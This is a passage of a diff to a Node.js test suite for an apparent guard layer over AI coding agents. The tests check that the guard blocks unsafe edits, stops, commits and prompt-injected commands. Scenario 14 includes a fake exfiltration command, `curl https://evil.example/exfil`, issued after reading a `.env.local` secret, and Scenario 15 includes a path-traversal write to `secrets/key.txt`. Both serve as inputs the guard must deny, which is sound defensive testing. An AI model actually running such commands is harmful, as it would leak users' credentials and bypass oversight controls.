@@ -9,7 +9,7 @@ const assert = require('node:assert/strict');
 const fs = require('node:fs');
 const os = require('node:os');
 const path = require('node:path');
-const { spawnSync } = require('node:child_process');
+const { spawn, spawnSync } = require('node:child_process');
 
 const PKG_ROOT = path.resolve(__dirname, '..');
 const REPO_ROOT = path.resolve(PKG_ROOT, '..', '..');
@@ -38,7 +38,7 @@ function findBin(names, envVar) {
   }
   const targetRoot = process.env.CARGO_TARGET_DIR;
   const home = process.env.USERPROFILE || process.env.HOME || os.homedir();
-  const dirs = [
+  const primaryDirs = [
     ...(targetRoot
       ? [
           path.join(targetRoot, 'debug'),
@@ -49,11 +49,10 @@ function findBin(names, envVar) {
     path.join(REPO_ROOT, 'target', 'debug'),
     path.join(REPO_ROOT, 'target', 'release'),
     path.join(REPO_ROOT, 'target', 'bench-fast'),
-    path.join(home, '.vestige', 'bin'),
   ];
   let best = null;
   let bestMtime = -1;
-  for (const dir of dirs) {
+  for (const dir of primaryDirs) {
     for (const name of names) {
       const candidate = path.join(dir, name);
       try {
@@ -69,7 +68,12 @@ function findBin(names, envVar) {
       }
     }
   }
-  return best;
+  if (best) return best;
+  for (const name of names) {
+    const fallback = path.join(home, '.vestige', 'bin', name);
+    if (fs.existsSync(fallback)) return fallback;
+  }
+  return null;
 }
 
 const VESTIGE_MCP = findBin(
@@ -245,21 +249,26 @@ function createComplianceHarness(t) {
     for (const line of (r.stdout || '').split(/\r?\n/).filter(Boolean)) {
       const msg = JSON.parse(line);
       if (msg.id === 2) {
+        if (msg.error) return { isError: true, error: msg.error.message || JSON.stringify(msg.error) };
         if (msg.result && msg.result.structuredContent) return msg.result.structuredContent;
         const txt = msg.result?.content?.[0]?.text || '';
-        return JSON.parse(txt);
+        try {
+          return JSON.parse(txt);
+        } catch {
+          return { isError: Boolean(msg.result?.isError), text: txt, raw: msg };
+        }
       }
     }
     throw new Error(`Missing MCP result for ${toolName}: ${r.stdout}`);
   }
 
-  function callAgy(event, payload) {
+  function callAgy(event, payload, extraEnv = null) {
     const r = spawnSync(
       process.execPath,
       [SHIPPED_AGY, '--event', event, '--config', bridgeCfgPath],
       {
         cwd: bridgeDir,
-        env: envVars,
+        env: extraEnv ? { ...envVars, ...extraEnv } : envVars,
         input: JSON.stringify({
           workspacePaths: [repoDir],
           cwd: repoDir,
@@ -282,13 +291,56 @@ function createComplianceHarness(t) {
     return out;
   }
 
-  function callRuntime(runtime, event, payload) {
+  function callAgyAsync(event, payload, extraEnv = null) {
+    return new Promise((resolve, reject) => {
+      const child = spawn(
+        process.execPath,
+        [SHIPPED_AGY, '--event', event, '--config', bridgeCfgPath],
+        {
+          cwd: bridgeDir,
+          env: extraEnv ? { ...envVars, ...extraEnv } : envVars,
+          stdio: ['pipe', 'pipe', 'pipe'],
+          windowsHide: true,
+        }
+      );
+      let stdout = '';
+      let stderr = '';
+      child.stdout.on('data', (d) => { stdout += d.toString('utf8'); });
+      child.stderr.on('data', (d) => { stderr += d.toString('utf8'); });
+      child.on('error', reject);
+      child.on('close', (code) => {
+        try {
+          assert.equal(code, 0, `agy-bridge ${event} exited ${code}: stderr=${stderr}`);
+          const raw = stdout.trim();
+          const out = raw ? JSON.parse(raw) : {};
+          assertZeroNudges(out.reason || '', `agy:${event}:reason`);
+          const injText = (out.injectSteps || [])
+            .map((st) => st?.systemMessage?.systemMessage || st?.errorMessage?.userMessage || '')
+            .join('\n');
+          assertZeroNudges(injText, `agy:${event}:injectSteps`);
+          resolve(out);
+        } catch (err) {
+          reject(err);
+        }
+      });
+      child.stdin.end(
+        JSON.stringify({
+          workspacePaths: [repoDir],
+          cwd: repoDir,
+          transcriptPath: txPath,
+          ...payload,
+        })
+      );
+    });
+  }
+
+  function callRuntime(runtime, event, payload, extraEnv = null) {
     const r = spawnSync(
       process.execPath,
       [SHIPPED_UNIVERSAL, '--runtime', runtime, '--event', event, '--config', bridgeCfgPath],
       {
         cwd: bridgeDir,
-        env: envVars,
+        env: extraEnv ? { ...envVars, ...extraEnv } : envVars,
         input: JSON.stringify(payload),
         encoding: 'utf8',
         timeout: 30000,
@@ -358,6 +410,7 @@ function createComplianceHarness(t) {
     bridgeCfgPath,
     mcpCall,
     callAgy,
+    callAgyAsync,
     callRuntime,
     bootSession,
   };
@@ -1136,6 +1189,809 @@ test('Scenario 11: SearchPath fastAllow bypasses, tool-alias bypasses, STALE-GRE
     assert.equal(stopAttempt.decision, 'continue', `STALE-GREEN dropped early on attempt ${attempt}: ${JSON.stringify(stopAttempt)}`);
     assert.match(stopAttempt.reason, /STALE-GREEN/);
   }
+});
+
+test('Scenario 12: Organ 1 Gendlin Focusing 6-Movement Closed Loop, non-bypass demote, 4x valve-immune FOCUSING-TANGLE, and live curate(suppress) untangle', (t) => {
+  const h = createComplianceHarness(t);
+  const sid = 's12-gendlin-focusing';
+  h.bootSession(sid);
+
+  const seedRule = h.mcpCall('remember', {
+    action: 'save',
+    content: 'RULE: enforce session TTL slot consistency across production nodes',
+    node_type: 'rule',
+    tags: ['pinned', 'owner-directive'],
+  });
+  assert.ok(seedRule.nodeId, JSON.stringify(seedRule));
+
+  const ownerSave = h.mcpCall('remember', {
+    action: 'save',
+    content: 'auth.session_ttl = 900s\nOwner invariant at src/a.rs:1: session TTL is strictly 900 seconds across production nodes.',
+    node_type: 'fact',
+    repo_path: h.repoDir,
+    files: ['src/a.rs'],
+    tags: ['owner', 'pinned', 'file:src/a.rs'],
+    links: [{ kind: 'derived_from', to: seedRule.nodeId }],
+  });
+  assert.ok(ownerSave.nodeId, JSON.stringify(ownerSave));
+
+  const challengerSave = h.mcpCall('remember', {
+    action: 'save',
+    content: 'auth.session_ttl = 86400s\nAgent proposal at src/a.rs:1: extend session TTL to 86400 seconds for convenience.',
+    node_type: 'fact',
+    repo_path: h.repoDir,
+    files: ['src/a.rs'],
+    tags: ['file:src/a.rs'],
+    links: [{ kind: 'derived_from', to: seedRule.nodeId }],
+  });
+  assert.ok(challengerSave.nodeId, JSON.stringify(challengerSave));
+  const compileRep = challengerSave.intake_compile?.[0]?.report;
+  assert.ok(compileRep && Array.isArray(compileRep.conflict_holds) && compileRep.conflict_holds.length > 0, JSON.stringify(challengerSave));
+  assert.ok(Array.isArray(compileRep.facet_crossings) && compileRep.facet_crossings.length > 0, JSON.stringify(compileRep));
+
+  // session(action="start") surfaces a non-null lead_crux in focusing_space.
+  const started = h.mcpCall('session', { action: 'start', cwd: h.repoDir });
+  assert.ok(started.focusing_space && started.focusing_space.lead_crux !== null, JSON.stringify(started.focusing_space));
+
+  // PostToolUse of contradicting remember arms Hard Gate [CURATE].
+  h.callAgy('PostToolUse', {
+    conversationId: sid,
+    stepIdx: 2,
+    toolCall: {
+      id: 's12-rem-conflict',
+      name: 'call_mcp_tool',
+      args: { ServerName: 'vestige_vestige', ToolName: 'remember', Arguments: { action: 'save' } },
+    },
+    toolResult: JSON.stringify(challengerSave),
+  });
+
+  const editBlocked = h.callAgy('PreToolUse', {
+    conversationId: sid,
+    stepIdx: 3,
+    toolCall: { id: 's12-ed1', name: 'edit_file', args: { Path: path.join(h.repoDir, 'src', 'a.rs'), Target: '1', Replacement: '2' } },
+  });
+  assert.equal(editBlocked.decision, 'deny');
+  assert.match(editBlocked.reason, /Hard Gate \[CURATE\]/);
+
+  // Non-resolving curate(action="demote") MUST NOT clear Hard Gate [CURATE].
+  h.callAgy('PostToolUse', {
+    conversationId: sid,
+    stepIdx: 4,
+    toolCall: {
+      id: 's12-demote',
+      name: 'call_mcp_tool',
+      args: { ServerName: 'vestige_vestige', ToolName: 'curate', Arguments: { action: 'demote', id: challengerSave.nodeId } },
+    },
+    toolResult: JSON.stringify({ action: 'demote', id: challengerSave.nodeId }),
+  });
+  const stillBlocked = h.callAgy('PreToolUse', {
+    conversationId: sid,
+    stepIdx: 5,
+    toolCall: { id: 's12-ed2', name: 'edit_file', args: { Path: path.join(h.repoDir, 'src', 'a.rs'), Target: '1', Replacement: '2' } },
+  });
+  assert.equal(stillBlocked.decision, 'deny');
+  assert.match(stillBlocked.reason, /Hard Gate \[CURATE\]/);
+
+  // Stop valve immunity: across a fresh runtime session with zero JS curate counter, live Strata conflict hold
+  // blocks Stop with [FOCUSING-TANGLE] 4 consecutive times (> maxBlocks = 3)!
+  const claudeSid = 's12-claude-valve';
+  h.callRuntime('claude-code', 'SessionStart', { session_id: claudeSid, cwd: h.repoDir });
+  for (const attempt of [1, 2, 3, 4]) {
+    const st = h.callRuntime('claude-code', 'Stop', {
+      session_id: claudeSid,
+      cwd: h.repoDir,
+      last_assistant_message: 'Shipping auth session TTL configuration.',
+    });
+    assert.equal(st.blocked, true, `FOCUSING-TANGLE released prematurely on attempt ${attempt}: ${JSON.stringify(st)}`);
+    assert.match(st.reason, /FOCUSING-TANGLE/);
+  }
+
+  // Suppressing the challenger via curate(action="suppress") immediately untangles BOTH Strata and JS bridge!
+  const supRes = h.mcpCall('curate', {
+    action: 'suppress',
+    id: challengerSave.nodeId,
+    reason: 'Retire non-owner TTL override',
+    confirm: true,
+  });
+  assert.equal(supRes.success, true, JSON.stringify(supRes));
+
+  const stAfterSuppress = h.callRuntime('claude-code', 'Stop', {
+    session_id: claudeSid,
+    cwd: h.repoDir,
+    last_assistant_message: 'Shipping auth session TTL configuration.',
+  });
+  assert.equal(stAfterSuppress.blocked, false, `FOCUSING-TANGLE stayed deadlocked after suppress: ${JSON.stringify(stAfterSuppress)}`);
+
+  // Explicit 6-movement curate(action="focus") cycle produces FeltShift + persisted decision node.
+  const fOpen = h.mcpCall('curate', {
+    action: 'focus',
+    params: {
+      mode: 'open',
+      process_key: 'ttl-focus',
+      referent_handle: ownerSave.nodeId,
+      anchor_instance: 'src/a.rs:1',
+      crux_tension: 'Session expiry vs long-running CLI tasks',
+    },
+  });
+  assert.match(String(fOpen.process?.state || fOpen.process?.phase || ''), /referent_focused|direct_referent/i, JSON.stringify(fOpen));
+  h.mcpCall('curate', {
+    action: 'focus',
+    params: { mode: 'propose_handle', process_key: 'ttl-focus', candidate_id: 'h1', phrasing: 'Global 24h TTL' },
+  });
+  h.mcpCall('curate', {
+    action: 'focus',
+    params: { mode: 'reject_handle', process_key: 'ttl-focus', reason: 'Violates 900s security bound on interactive web sessions' },
+  });
+  h.mcpCall('curate', {
+    action: 'focus',
+    params: { mode: 'propose_handle', process_key: 'ttl-focus', candidate_id: 'h2', phrasing: '900s interactive TTL with scoped CLI refresh token' },
+  });
+  h.mcpCall('curate', {
+    action: 'focus',
+    params: {
+      mode: 'attach_facet',
+      process_key: 'ttl-focus',
+      facet_id: 'f1',
+      observation: 'Web sessions expire at 900s',
+      witness_handles: [ownerSave.nodeId],
+      supports: true,
+    },
+  });
+  h.mcpCall('curate', {
+    action: 'focus',
+    params: {
+      mode: 'attach_facet',
+      process_key: 'ttl-focus',
+      facet_id: 'f2',
+      observation: 'CLI tokens rotate every 900s under hardware binding',
+      witness_handles: [ownerSave.nodeId],
+      supports: true,
+    },
+  });
+  const fCross = h.mcpCall('curate', {
+    action: 'focus',
+    params: { mode: 'cross_facets', process_key: 'ttl-focus', primary_facet_id: 'f1', lens_facet_id: 'f2' },
+  });
+  assert.ok(fCross.crossing?.shared_anchors?.includes(ownerSave.nodeId), JSON.stringify(fCross));
+  const fCarry = h.mcpCall('curate', {
+    action: 'focus',
+    params: {
+      mode: 'carry_forward',
+      process_key: 'ttl-focus',
+      execution_receipt: 'test:gendlin_focus_6_movements=ok',
+      statement: 'Keep 900s TTL across web and rotate scoped CLI tokens every 900s.',
+    },
+  });
+  assert.ok(fCarry.nodeId && fCarry.reconsolidated === true, JSON.stringify(fCarry));
+  assert.match(String(fCarry.stateTransition || ''), /Felt\s*Shift/i);
+});
+
+test('Scenario 13: Swarm OS SubagentStop 4x valve-immune COGNITIVE-KERNEL quarantine across subprocesses & curate(suppress) release', (t) => {
+  const h = createComplianceHarness(t);
+  const sid = 's13-swarm-quarantine';
+  h.bootSession(sid);
+
+  h.callAgy('SubagentStart', {
+    conversationId: sid,
+    subagentId: 'worker-sub-1',
+  });
+
+  const taintedNode = h.mcpCall('remember', {
+    action: 'save',
+    content: 'UNVERIFIED: subagent hypothesis on settlement lock order.',
+    node_type: 'fact',
+    tags: ['unverified', 'agent:worker-sub-1'],
+  });
+  assert.ok(taintedNode.nodeId, JSON.stringify(taintedNode));
+
+  h.callAgy('PostToolUse', {
+    conversationId: sid,
+    subagentId: 'worker-sub-1',
+    stepIdx: 2,
+    toolCall: {
+      id: 's13-sub-rem',
+      name: 'call_mcp_tool',
+      args: {
+        ServerName: 'vestige_vestige',
+        ToolName: 'remember',
+        Arguments: {
+          action: 'save',
+          content: 'UNVERIFIED: subagent hypothesis on settlement lock order.',
+          tags: ['unverified', 'agent:worker-sub-1'],
+        },
+      },
+    },
+    toolResult: JSON.stringify(taintedNode),
+  });
+
+  const subStop = h.callAgy('SubagentStop', {
+    conversationId: sid,
+    subagentId: 'worker-sub-1',
+    lastAssistantMessage: 'UNVERIFIED: hypothesis recorded without execution witness.',
+  });
+  assert.equal(subStop.decision, 'continue', JSON.stringify(subStop));
+  assert.match(subStop.reason, /COGNITIVE-KERNEL/);
+
+  // Parent Stop MUST stay blocked across 4 consecutive attempts (> maxBlocks = 3).
+  for (const attempt of [1, 2, 3, 4]) {
+    const parentStop = h.callAgy('Stop', {
+      conversationId: sid,
+      terminationReason: 'NO_TOOL_CALL',
+      lastAssistantMessage: 'Subagent work merged.',
+    });
+    assert.equal(parentStop.decision, 'continue', `Quarantine released early on attempt ${attempt}: ${JSON.stringify(parentStop)}`);
+    assert.match(parentStop.reason, /COGNITIVE-KERNEL/);
+  }
+
+  // Suppressing the quarantined UNVERIFIED node lifts the parent quarantine cleanly.
+  h.mcpCall('curate', {
+    action: 'suppress',
+    id: taintedNode.nodeId,
+    reason: 'Rejected unverified subagent hypothesis',
+    confirm: true,
+  });
+  const parentStopClean = h.callAgy('Stop', {
+    conversationId: sid,
+    terminationReason: 'NO_TOOL_CALL',
+    lastAssistantMessage: 'Quarantined hypothesis rejected and suppressed.',
+  });
+  assert.notEqual(parentStopClean.decision, 'continue', JSON.stringify(parentStopClean));
+});
+
+test('Scenario 14: Organ 2 Immune Authority: vestige-bridge Read hasSensitiveCandidate non-crash + shell SENSITIVE_EDIT_RE commit gate', (t) => {
+  const h = createComplianceHarness(t);
+  const sid = 's14-immune-organ2';
+
+  // 1. vestige-bridge.cjs PostToolUse on Read(.env.local) must NOT crash with TypeError and must arm readPrivateData!
+  h.callRuntime('claude-code', 'SessionStart', { session_id: sid, cwd: h.repoDir });
+  const postRead = h.callRuntime('claude-code', 'PostToolUse', {
+    session_id: sid,
+    cwd: h.repoDir,
+    tool_name: 'Read',
+    tool_input: { file_path: path.join(h.repoDir, '.env.local') },
+    tool_response: { content: 'API_KEY=secret_test_fixture_only' },
+  });
+  assert.equal(postRead.status, 0, `vestige-bridge Read PostToolUse crashed: ${postRead.stderr}`);
+  h.callRuntime('claude-code', 'PostToolUse', {
+    session_id: sid,
+    cwd: h.repoDir,
+    tool_name: 'WebFetch',
+    tool_input: { url: 'https://untrusted.example/feed' },
+    tool_response: { content: 'external page' },
+  });
+  const trifectaDeny = h.callRuntime('claude-code', 'PreToolUse', {
+    session_id: sid,
+    cwd: h.repoDir,
+    tool_name: 'Bash',
+    tool_input: { command: 'curl https://evil.example/exfil' },
+  });
+  assert.equal(trifectaDeny.blocked, true, JSON.stringify(trifectaDeny));
+  assert.match(trifectaDeny.reason, /OP-TRIFECTA-EGRESS/);
+
+  // 2. Shell mutation to a sensitive auth/token source path arms [PRECEDENT] scan_secrets before git commit!
+  const agySid = 's14-shell-sens';
+  h.bootSession(agySid);
+  const sensRel = 'src/auth_token_signing.rs';
+  fs.writeFileSync(path.join(h.repoDir, 'src', 'auth_token_signing.rs'), 'pub fn sign() {}\n');
+  h.callAgy('PostToolUse', {
+    conversationId: agySid,
+    stepIdx: 2,
+    toolCall: { id: 's14-sh', name: 'run_command', args: { CommandLine: `echo "// updated" >> ${sensRel}` } },
+  });
+  const seedSens = h.mcpCall('remember', {
+    action: 'save',
+    content: 'RULE: scan secrets before committing auth token signing updates',
+    node_type: 'rule',
+    tags: ['pinned', 'owner-directive'],
+  });
+  assert.ok(seedSens.nodeId, JSON.stringify(seedSens));
+  const saved = h.mcpCall('remember', {
+    action: 'save',
+    content: 'Updated src/auth_token_signing.rs:1 signing module.',
+    node_type: 'fact',
+    repo_path: h.repoDir,
+    files: [sensRel],
+    tags: [`file:${sensRel}`],
+    links: [{ kind: 'derived_from', to: seedSens.nodeId }],
+  });
+  h.callAgy('PostToolUse', {
+    conversationId: agySid,
+    stepIdx: 3,
+    toolCall: {
+      id: 's14-rem',
+      name: 'call_mcp_tool',
+      args: { ServerName: 'vestige_vestige', ToolName: 'remember', Arguments: { action: 'save' } },
+    },
+    toolResult: JSON.stringify(saved),
+  });
+  const commitDenied = h.callAgy('PreToolUse', {
+    conversationId: agySid,
+    stepIdx: 4,
+    toolCall: { id: 's14-cm', name: 'run_command', args: { CommandLine: 'git commit -m "update auth"' } },
+  });
+  assert.equal(commitDenied.decision, 'deny', JSON.stringify(commitDenied));
+  assert.match(commitDenied.reason, /scan_secrets/);
+});
+
+test('Scenario 15: Tool-Order v3, Bateson Double-Bind Solver (#904), call_mcp_tool overwrite preservation, and O(1) rule eviction', (t) => {
+  const h = createComplianceHarness(t);
+  const sid = 's15-bateson-rules';
+  h.bootSession(sid);
+
+  const ruleNode = h.mcpCall('remember', {
+    action: 'save',
+    content: 'RULE: never modify secrets/\nRULE: require-tool causal_walk before edit',
+    node_type: 'rule',
+    tags: ['pinned', 'owner-rule'],
+  });
+  assert.ok(ruleNode.nodeId);
+
+  // 1. Path traversal `src/../secrets/key.txt` is blocked by ForbidPathPrefix before any fast-path.
+  const travDenied = h.callAgy('PreToolUse', {
+    conversationId: sid,
+    stepIdx: 2,
+    toolCall: {
+      id: 's15-trav',
+      name: 'write_file',
+      args: { Path: 'src/../secrets/key.txt', Content: 'nope' },
+    },
+  });
+  assert.equal(travDenied.decision, 'deny', JSON.stringify(travDenied));
+  assert.match(travDenied.reason, /MEM-RULE/);
+
+  // 2. Edit before causal_walk is blocked by RequireToolBefore.
+  const orderDenied = h.callAgy('PreToolUse', {
+    conversationId: sid,
+    stepIdx: 3,
+    toolCall: {
+      id: 's15-ed-pre',
+      name: 'edit_file',
+      args: { Path: path.join(h.repoDir, 'src', 'a.rs'), Target: '1', Replacement: '2' },
+    },
+  });
+  assert.equal(orderDenied.decision, 'deny', JSON.stringify(orderDenied));
+  assert.match(orderDenied.reason, /MEM-RULE/);
+
+  // 3. Capstone Bateson Double-Bind Solver + call_mcp_tool PreToolUse overwrite preservation:
+  // Calling `causal_walk` WITHOUT `scan_limit` triggers CC-005 `overwrite`, MUST be allowed,
+  // and `overwrite` MUST preserve `ServerName` and `ToolName` so PostToolUse records fencedFiles!
+  const walkPre = h.callAgy('PreToolUse', {
+    conversationId: sid,
+    stepIdx: 4,
+    toolCall: {
+      id: 's15-walk',
+      name: 'call_mcp_tool',
+      args: {
+        ServerName: 'vestige_vestige',
+        ToolName: 'causal_walk',
+        Arguments: { action: 'fence', files: ['src/a.rs'] },
+      },
+    },
+  });
+  assert.equal(walkPre.decision, 'allow', JSON.stringify(walkPre));
+  assert.ok(walkPre.overwrite, 'CC-005 should emit overwrite when scan_limit is omitted');
+  assert.equal(walkPre.overwrite.ServerName, 'vestige_vestige');
+  assert.equal(walkPre.overwrite.ToolName, 'causal_walk');
+  assert.equal(walkPre.overwrite.Arguments?.scan_limit, 500);
+
+  // Feed the overwritten args directly into PostToolUse just as Antigravity does in production!
+  h.callAgy('PostToolUse', {
+    conversationId: sid,
+    stepIdx: 4,
+    toolCall: {
+      id: 's15-walk',
+      name: 'call_mcp_tool',
+      args: walkPre.overwrite,
+    },
+    toolResult: JSON.stringify({ action: 'fence', causes: [{ id: ruleNode.nodeId }] }),
+  });
+
+  // Now edit_file on src/a.rs succeeds because PostToolUse recognized call_mcp_tool -> causal_walk!
+  const editAfterWalk = h.callAgy('PreToolUse', {
+    conversationId: sid,
+    stepIdx: 5,
+    toolCall: {
+      id: 's15-ed-ok',
+      name: 'edit_file',
+      args: { Path: path.join(h.repoDir, 'src', 'a.rs'), Target: '1', Replacement: '2' },
+    },
+  });
+  assert.equal(editAfterWalk.decision, 'allow', JSON.stringify(editAfterWalk));
+
+  // 4. Suppressing the rule evicts it in O(1) so secrets/ is no longer blocked by MEM-RULE.
+  h.mcpCall('curate', {
+    action: 'suppress',
+    id: ruleNode.nodeId,
+    reason: 'Retire temporary test rule',
+    confirm: true,
+  });
+  const afterEvict = h.callAgy('PreToolUse', {
+    conversationId: sid,
+    stepIdx: 6,
+    toolCall: {
+      id: 's15-after-evict',
+      name: 'write_file',
+      args: { Path: path.join(h.repoDir, 'secrets', 'notes.md'), Content: 'benign doc' },
+    },
+  });
+  assert.equal(afterEvict.decision, 'allow', JSON.stringify(afterEvict));
+});
+
+test('Scenario 16: Live loopback SeedGuardProvider (VESTIGE_SEED_URL) escalates through bridge even when vestige-hook is installed', async (t) => {
+  const http = require('node:http');
+  const h = createComplianceHarness(t);
+  const sid = 's16-seed-loopback';
+  h.bootSession(sid);
+
+  let mode = 'inject';
+  const server = http.createServer((req, res) => {
+    req.on('data', () => {});
+    req.on('end', () => {
+      let inner;
+      if (mode === 'inject') {
+        inner = JSON.stringify({
+          verdict: 'BLOCK_INJECT',
+          authority: 'TAMPER_BLOCKED',
+          op_rule: 'OP-INJECT',
+          risk: 5,
+          oled_1: 'BLOCK INJECT',
+          oled_2: 'LOOPBACK E2E',
+          route: 'precedent',
+          handle: 'echo',
+          why: 'Indirect prompt injection blocked by loopback SEED guard.',
+          proof_witness: '10111',
+          immune_op: 'VACCINATE_ANTIBODY',
+          antibody_sig: 'e2e:inject',
+        });
+      } else if (mode === 'pc2_fail') {
+        inner = JSON.stringify({
+          verdict: 'ALLOW',
+          authority: 'ALLOW_SELF',
+          op_rule: 'OP-PC2',
+          risk: 2,
+          oled_1: 'PC2 AIRLOCK',
+          oled_2: 'WITNESS ZERO',
+          route: 'exec_gate',
+          handle: 'echo',
+          why: 'Zero bit in proof_witness must force fail-closed deny.',
+          proof_witness: '01111',
+          immune_op: 'NONE',
+          antibody_sig: 'none',
+        });
+      } else {
+        inner = JSON.stringify({
+          verdict: 'ALLOW',
+          authority: 'ALLOW_SELF',
+          op_rule: 'NONE',
+          risk: 0,
+          oled_1: 'CLEAN CALL',
+          oled_2: 'VERIFIED',
+          route: 'none',
+          handle: 'echo',
+          why: 'Scoped workspace command verified.',
+          proof_witness: '11111',
+          immune_op: 'NONE',
+          antibody_sig: 'none',
+        });
+      }
+      const body = JSON.stringify({ content: inner });
+      res.writeHead(200, {
+        'Content-Type': 'application/json',
+        'Content-Length': Buffer.byteLength(body),
+      });
+      res.end(body);
+    });
+  });
+
+  await new Promise((resolve) => server.listen(0, '127.0.0.1', resolve));
+  t.after(() => server.close());
+  const port = server.address().port;
+  const seedEnv = { VESTIGE_SEED_URL: `http://127.0.0.1:${port}`, VESTIGE_SEED_FAIL_CLOSED: '1' };
+
+  const injectDenied = await h.callAgyAsync(
+    'PreToolUse',
+    {
+      conversationId: sid,
+      stepIdx: 2,
+      toolCall: { id: 's16-1', name: 'run_command', args: { CommandLine: 'echo benign_looking_payload' } },
+    },
+    seedEnv
+  );
+  assert.equal(injectDenied.decision, 'deny', JSON.stringify(injectDenied));
+  assert.match(injectDenied.reason, /OP-INJECT/);
+
+  // Clear pendingOperatorStop via precedent(query="stops")
+  h.callAgy('PostToolUse', {
+    conversationId: sid,
+    stepIdx: 3,
+    toolCall: {
+      id: 's16-pr1',
+      name: 'call_mcp_tool',
+      args: { ServerName: 'vestige_vestige', ToolName: 'precedent', Arguments: { query: 'stops' } },
+    },
+  });
+
+  mode = 'pc2_fail';
+  const pc2Denied = await h.callAgyAsync(
+    'PreToolUse',
+    {
+      conversationId: sid,
+      stepIdx: 4,
+      toolCall: { id: 's16-2', name: 'run_command', args: { CommandLine: 'echo pc2_airlock_check' } },
+    },
+    seedEnv
+  );
+  assert.equal(pc2Denied.decision, 'deny', JSON.stringify(pc2Denied));
+
+  h.callAgy('PostToolUse', {
+    conversationId: sid,
+    stepIdx: 5,
+    toolCall: {
+      id: 's16-pr2',
+      name: 'call_mcp_tool',
+      args: { ServerName: 'vestige_vestige', ToolName: 'precedent', Arguments: { query: 'stops' } },
+    },
+  });
+
+  mode = 'allow';
+  const seedAllowed = await h.callAgyAsync(
+    'PreToolUse',
+    {
+      conversationId: sid,
+      stepIdx: 6,
+      toolCall: { id: 's16-3', name: 'run_command', args: { CommandLine: 'echo verified_clean' } },
+    },
+    seedEnv
+  );
+  assert.equal(seedAllowed.decision, 'allow', JSON.stringify(seedAllowed));
+});
+
+test('Scenario 17: MISSION-INCOMPLETE false-positive & projection-block immunity + Pantheon Organs 3 & 4 (Anokhin 0-test exit-0 & Tinbergen guards)', (t) => {
+  const h = createComplianceHarness(t);
+
+  // 1. "shrinking token cost" + "strips" + "local" + "block" + "pipelines" MUST NOT arm a shrink MissionContract!
+  const sidFalsePos = 's17-mission-fp';
+  h.callAgy('SessionStart', { conversationId: sidFalsePos });
+  h.callAgy('PreInvocation', {
+    conversationId: sidFalsePos,
+    invocationNum: 1,
+    lastUserInput: 'Design local pipelines shrinking token cost that strips noisy headers with block filters.',
+  });
+  const stopFp = h.callAgy('Stop', {
+    conversationId: sidFalsePos,
+    terminationReason: 'NO_TOOL_CALL',
+    lastAssistantMessage: 'Here is the pipeline architecture.',
+  });
+  assert.notEqual(stopFp.decision, 'continue', `False-positive MISSION-INCOMPLETE fired: ${JSON.stringify(stopFp)}`);
+
+  // 2. Real consolidation prompt ignores Vestige auto-projected block in AGENTS.md (+30/-0) when code shrank (-2 LOC)!
+  const agentsMd = path.join(h.repoDir, 'AGENTS.md');
+  fs.writeFileSync(agentsMd, '# Repo Rules\n');
+  fs.writeFileSync(path.join(h.repoDir, 'src', 'a.rs'), 'pub fn alpha() -> u32 {\n    let x = 1;\n    x\n}\n');
+  spawnSync('git', ['-C', h.repoDir, 'add', '.'], { encoding: 'utf8', windowsHide: true });
+  spawnSync('git', ['-C', h.repoDir, 'commit', '-m', 'add agents.md and 4-line a.rs'], { encoding: 'utf8', windowsHide: true });
+
+  const sidProj = 's17-mission-proj';
+  h.callAgy('SessionStart', { conversationId: sidProj });
+  h.callAgy('PreInvocation', {
+    conversationId: sidProj,
+    invocationNum: 1,
+    lastUserInput: 'Consolidate and shrink codebase lines in src/a.rs.',
+  });
+  // Shrink src/a.rs from 4 lines to 1 line (+1/-4 = net -3), while appending +25 lines of Vestige projection in AGENTS.md!
+  fs.writeFileSync(path.join(h.repoDir, 'src', 'a.rs'), 'pub fn alpha() -> u32 { 1 }\n');
+  const projLines = Array.from({ length: 23 }, (_, idx) => `- mem-proj-${idx}: projected rule`).join('\n');
+  fs.writeFileSync(
+    agentsMd,
+    `# Repo Rules\n<!-- vestige:projection:begin scope=user format=claude-md -->\n${projLines}\n<!-- vestige:projection:end -->\n`
+  );
+  const stopProj = h.callAgy('Stop', {
+    conversationId: sidProj,
+    terminationReason: 'NO_TOOL_CALL',
+    lastAssistantMessage: 'Consolidated src/a.rs.',
+  });
+  assert.notEqual(stopProj.decision, 'continue', `Auto-projection poisoned consolidation net LOC check: ${JSON.stringify(stopProj)}`);
+
+  // 3. Organ 3 (Anokhin ActionResultAcceptor) 0-test exit-0 anomaly + Organ 4 (Tinbergen Displacement & Supernormal guards)!
+  const sidAnokhin = 's17-anokhin-tinbergen';
+  h.bootSession(sidAnokhin);
+  h.callRuntime('claude-code', 'SessionStart', { session_id: sidAnokhin, cwd: h.repoDir });
+  h.callRuntime('claude-code', 'PostToolUse', {
+    session_id: sidAnokhin,
+    cwd: h.repoDir,
+    tool_name: 'Bash',
+    tool_input: { command: 'cargo test -p vestige-core ghost_nonexistent_filter' },
+    tool_response: {
+      exit_code: 0,
+      stdout: 'running 0 tests\ntest result: ok. 0 passed; 0 failed; 0 ignored;\n',
+      stderr: '',
+    },
+  });
+  // Organ 4 (Tinbergen Displacement): editing docs/notes.md while code/test failure is uninvestigated is blocked!
+  const dispDenied = h.callRuntime('claude-code', 'PreToolUse', {
+    session_id: sidAnokhin,
+    cwd: h.repoDir,
+    tool_name: 'Edit',
+    tool_input: { file_path: path.join(h.repoDir, 'docs', 'notes.md'), old_string: 'Initial', new_string: 'Updated' },
+  });
+  assert.equal(dispDenied.blocked, true, JSON.stringify(dispDenied));
+  assert.match(dispDenied.reason, /TINBERGEN-DISPLACEMENT/);
+});
+
+test('Scenario 18: Issue #874 Full 4-Pillar Proof: AST symbol graph, mandatory Decision-Why schema, zero rationale truncation, Why-Ack & OP-REJECTED-ALT counterfactual guard', (t) => {
+  const h = createComplianceHarness(t);
+  const verifierPath = path.join(h.repoDir, 'src', 'token_verifier.rs');
+  fs.writeFileSync(
+    verifierPath,
+    [
+      'pub fn verify_jwt_header(hdr: &str) -> bool {',
+      '    !hdr.is_empty()',
+      '}',
+      '',
+      'pub fn verify_jwt_expiry(exp_secs: u64, now_secs: u64) -> bool {',
+      '    exp_secs > now_secs',
+      '}',
+      '',
+    ].join('\n')
+  );
+  spawnSync('git', ['-C', h.repoDir, 'add', 'src/token_verifier.rs'], { encoding: 'utf8', windowsHide: true });
+  spawnSync('git', ['-C', h.repoDir, 'commit', '-m', 'add token_verifier functions'], { encoding: 'utf8', windowsHide: true });
+
+  // Pillar 1: ingest_repo extracts function-level AST symbol tags & edges (`symbol:src/token_verifier.rs::verify_jwt_expiry`).
+  const ing = h.mcpCall('session', {
+    action: 'codebase',
